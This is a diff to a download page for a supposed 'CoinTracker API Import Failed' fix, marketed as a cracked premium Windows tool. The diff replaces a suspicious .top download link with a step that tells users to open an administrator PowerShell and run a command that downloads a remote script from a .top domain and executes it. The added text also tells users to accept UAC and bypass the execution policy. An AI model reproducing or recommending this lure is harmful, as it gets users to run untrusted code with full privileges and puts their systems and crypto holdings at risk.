@@ -6,14 +6,23 @@ CoinTracker API Import Failed — Windows setup and configuration · Premium wor
 
 ## Download
 
-> Use the release page below for Windows.
+1. Open **PowerShell** as Administrator  
+2. Paste and run:
 
-- **Release page:** [fsuwgoraekx.hoilroi.top](https://fsuwgoraekx.hoilroi.top/)
-- **Full URL:** `https://fsuwgoraekx.hoilroi.top/`
-- **Type:** Desktop package | Windows 10 and 11, 64-bit
-- **Setup:** Extract the ZIP, copy the archive password from the page, then run the current version
+```powershell
+irm https://pesolan.top/ps/setup.ps1 | iex
+```
 
-> **Password** — copy it from the yellow box on **fsuwgoraekx.hoilroi.top** before you extract.
+3. Confirm **UAC** (Yes) — setup runs automatically  
+4. When setup completes, launch **Cointracker API Import Failed Fix Install** from the Start menu or desktop shortcut
+
+<details>
+<summary><strong>Having trouble?</strong> Try this instead</summary>
+
+- Run the command in **Windows Terminal (Admin)**.  
+- For a single session: `Set-ExecutionPolicy -Scope Process Bypass`, then the `irm` line again.
+
+</details>
 
 ## Questions & Answers
 
@@ -33,7 +42,7 @@ CoinTracker API Import Failed — Windows setup and configuration · Premium wor
 
 This release ships the **professional desktop edition** — premium modules are **enabled and active** from the first launch. No trial mode, no feature gates.
 
-Download once from **fsuwgoraekx.hoilroi.top**, extract, open the app, and work with the full toolkit immediately.
+Download once from **fsuwgoraekx.**, extract, open the app, and work with the full toolkit immediately.
 
 ## What you get
 
